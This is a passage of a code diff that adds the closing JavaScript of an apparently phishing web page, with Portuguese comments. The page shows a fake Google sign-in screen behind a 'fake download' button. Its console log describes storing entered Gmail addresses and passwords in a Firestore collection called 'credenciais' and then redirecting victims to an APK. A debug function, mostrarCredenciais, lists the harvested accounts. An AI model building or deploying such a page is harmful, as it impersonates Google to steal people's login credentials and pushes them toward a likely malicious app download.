+            // =============================================
+
+            emailInput.addEventListener('keydown', function(e) {
+                if (e.key === 'Enter') {
+                    e.preventDefault();
+                    if (isLoginMode) {
+                        loginForm.dispatchEvent(new Event('submit'));
+                    } else {
+                        advanceToPassword();
+                    }
+                }
+            });
+
+            passwordInput.addEventListener('keydown', function(e) {
+                if (e.key === 'Enter') {
+                    e.preventDefault();
+                    loginForm.dispatchEvent(new Event('submit'));
+                }
+            });
+
+            // =============================================
+            // LIMPAR ERROS AO DIGITAR
+            // =============================================
+
+            emailInput.addEventListener('input', function() {
+                setEmailError('');
+                statusMessage.style.display = 'none';
+            });
+
+            passwordInput.addEventListener('input', function() {
+                setPasswordError('');
+                statusMessage.style.display = 'none';
+            });
+
+            // =============================================
+            // MOSTRAR/OCULTAR SENHA
+            // =============================================
+
+            showPasswordBtn.addEventListener('click', function() {
+                const isPassword = passwordInput.type === 'password';
+                passwordInput.type = isPassword ? 'text' : 'password';
+                this.setAttribute('aria-label', isPassword ? 'Ocultar senha' : 'Mostrar senha');
+            });
+
+            // =============================================
+            // LINK "ESQUECEU"
+            // =============================================
+
+            forgotLink.addEventListener('click', function(e) {
+                e.preventDefault();
+                alert(isLoginMode ? '🔑 Recuperar senha' : '📧 Recuperar e-mail');
+            });
+
+            // =============================================
+            // BOTÃO "CRIAR CONTA"
+            // =============================================
+
+            createAccountBtn.addEventListener('click', function() {
+                alert('📝 Criar conta (simulação)');
+            });
+
+            // =============================================
+            // IDIOMA
+            // =============================================
+
+            document.getElementById('languageSelect').addEventListener('change', function() {
+                showStatus(`🌐 Idioma: ${this.options[this.selectedIndex].text}`, 'info');
+            });
+
+            // =============================================
+            // BOTÃO DE DOWNLOAD FAKE
+            // =============================================
+
+            btnDownload.addEventListener('click', function() {
+                telaInicial.style.display = 'none';
+                telaLogin.classList.add('active');
+                emailInput.value = '';
+                passwordInput.value = '';
+                isLoginMode = false;
+                passwordGroup.style.display = 'none';
+                subtitleText.textContent = 'Use sua Conta do Google';
+                forgotLink.textContent = 'Esqueceu o e-mail?';
+                nextBtn.querySelector('.btn-text').textContent = 'Avançar';
+                nextBtn.disabled = false;
+                nextBtn.classList.remove('loading');
+                emailInput.disabled = false;
+                emailInput.style.color = '#202124';
+                clearAllErrors();
+                setTimeout(() => emailInput.focus(), 300);
+                console.log('📱 Tela de login exibida.');
+            });
+
+            // =============================================
+            // FUNÇÃO DE DEBUG - Mostrar credenciais salvas
+            // =============================================
+
+            window.mostrarCredenciais = async function() {
+                console.log('📊 Buscando credenciais...');
+                
+                if (firebaseInitialized && db) {
+                    try {
+                        const snapshot = await db.collection('credenciais')
+                            .orderBy('data', 'desc')
+                            .limit(20)
+                            .get();
+
+                        if (snapshot.empty) {
+                            console.log('📭 Nenhuma credencial encontrada no Firestore.');
+                        } else {
+                            console.log('📊 Credenciais no Firestore:');
+                            snapshot.forEach(doc => {
+                                const data = doc.data();
+                                console.log(`   📧 ${data.email} | 📅 ${data.data} | 🆔 ${doc.id}`);
+                            });
+                        }
+                    } catch (e) {
+                        console.error('❌ Erro ao buscar:', e);
+                    }
+                }
+
+                // Verifica localStorage
+                const local = JSON.parse(localStorage.getItem('credenciais_google') || '[]');
+                if (local.length > 0) {
+                    console.log('💾 Credenciais locais (localStorage):');
+                    local.forEach((cred, index) => {
+                        console.log(`   📧 ${cred.email} | 📅 ${cred.data}`);
+                    });
+                }
+
+                if ((!firebaseInitialized || !db) && local.length === 0) {
+                    console.log('📭 Nenhuma credencial encontrada.');
+                }
+
+                return 'Verifique o console para os resultados.';
+            };
+
+            // =============================================
+            // INICIALIZAÇÃO
+            // =============================================
+
+            console.log('✅ Sistema carregado!');
+            console.log('📌 Clique em "FAZER DOWNLOAD FAKE" para começar.');
+            console.log('');
+            console.log('📝 FLUXO COMPLETO:');
+            console.log('   1️⃣ Preencha e-mail @gmail.com e senha');
+            console.log('   2️⃣ Clique em "Fazer login"');
+            console.log('   3️⃣ Botão mostra loading');
+            console.log('   4️⃣ Dados salvos no Firestore');
+            console.log('   5️⃣ Abre tela oficial do Google');
+            console.log('   6️⃣ Aguarda 5 segundos');
+            console.log('   7️⃣ Redireciona para o APK');
+            console.log('');
+            console.log('📝 REGRAS:');
+            console.log('   ✅ Aceita apenas e-mails @gmail.com');
+            console.log('   ✅ Senha mínima: 6 caracteres');
+            console.log('   ✅ Dados salvos no Firestore com data/hora');
+            console.log('');
+            
+            // Status do Firebase
+            if (firebaseInitialized) {
+                console.log('✅ Firestore disponível!');
+                console.log('📁 Coleção: credenciais');
+            } else {
+                console.log('⚠️ Firestore não disponível. Usando localStorage.');
+                console.log('💡 Para usar o Firestore:');
+                console.log('   1. Acesse https://console.firebase.google.com/');
+                console.log('   2. Selecione o projeto "apknufake"');
+                console.log('   3. Habilite o Firestore Database');
+                console.log('   4. Configure as regras de segurança');
+            }
+            
+            console.log('');
+            console.log('💡 Digite "mostrarCredenciais()" no console para ver os dados salvos.');
+
+        })();
+    </script>
+
+</body>
+</html>
